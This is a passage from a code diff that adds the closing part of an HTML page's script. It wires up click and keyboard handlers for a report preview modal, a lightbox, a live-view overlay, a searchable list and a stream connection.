+    if (ev.target === lv || ev.target.classList.contains('lv-stage')) closeLiveView();
+  });
+  $('rmDownload').addEventListener('click', downloadCurrentReport);
+  $('rmPrint').addEventListener('click', () => {
+    const win = $('rmFrame').contentWindow;
+    if (win) win.print();
+  });
+  $('rmClose').addEventListener('click', closeReportPreview);
+  $('reportModal').addEventListener('click', ev => {
+    if (ev.target === $('reportModal')) closeReportPreview();
+  });
+  listEl.addEventListener('click', ev => {
+    const btn = ev.target.closest('[data-id]');
+    if (!btn) return;
+    selectedId = btn.dataset.id;
+    render();
+  });
+  searchEl.addEventListener('input', render);
+  autoEl.addEventListener('change', connectStream);
+  document.addEventListener('keydown', ev => {
+    if (!$('reportModal').hidden) {
+      if (ev.key === 'Escape') closeReportPreview();
+      return;
+    }
+    if (!lb.hidden) {
+      if (ev.key === 'Escape') closeLightbox();
+      else if (ev.key === 'ArrowLeft') moveLightbox(-1);
+      else if (ev.key === 'ArrowRight') moveLightbox(1);
+      return;
+    }
+    if (!lv.hidden && ev.key === 'Escape') closeLiveView();
+  });
+  connectStream();
+  load();
+}
+
+</script>
+</body>
+</html>
